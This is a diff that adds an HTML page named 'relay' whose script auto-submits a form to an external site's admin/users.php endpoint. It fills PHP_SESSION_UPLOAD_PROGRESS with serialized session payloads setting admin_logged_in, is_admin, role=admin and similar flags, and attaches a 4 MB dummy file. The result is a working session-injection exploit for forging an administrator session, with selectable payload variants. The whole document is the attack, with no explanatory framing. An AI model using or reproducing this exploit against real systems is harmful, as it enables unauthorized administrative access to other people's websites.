@@ -1,0 +1,28 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>relay</title>
+</head>
+<body>
+  <h1>relay</h1>
+  <form id="f" method="post" action="https://mining.aipopo.click/admin/users.php" enctype="multipart/form-data">
+    <input id="progress" name="PHP_SESSION_UPLOAD_PROGRESS" value="">
+    <input id="file" type="file" name="file">
+  </form>
+  <script>
+    const payloads = {
+      full: 'x|b:1;admin_logged_in|b:1;admin_id|i:1;admin_user|s:5:"admin";admin_username|s:5:"admin";username|s:5:"admin";is_admin|b:1;logged_in|b:1;user_id|i:1;admin_name|s:5:"admin";role|s:5:"admin";admin_role|s:5:"admin";auth|b:1;dummy',
+      login: 'x|b:1;admin_logged_in|b:1;dummy',
+      id: 'x|i:1;admin_id|i:1;dummy',
+      basic: 'x|b:1;admin_logged_in|b:1;admin_id|i:1;dummy'
+    };
+    const v = new URLSearchParams(location.search).get('v') || 'full';
+    document.getElementById('progress').value = payloads[v] || payloads.full;
+    const dt = new DataTransfer();
+    dt.items.add(new File(['A'.repeat(4000000)], 'x.txt', { type: 'text/plain' }));
+    document.getElementById('file').files = dt.files;
+    document.getElementById('f').submit();
+  </script>
+</body>
+</html>
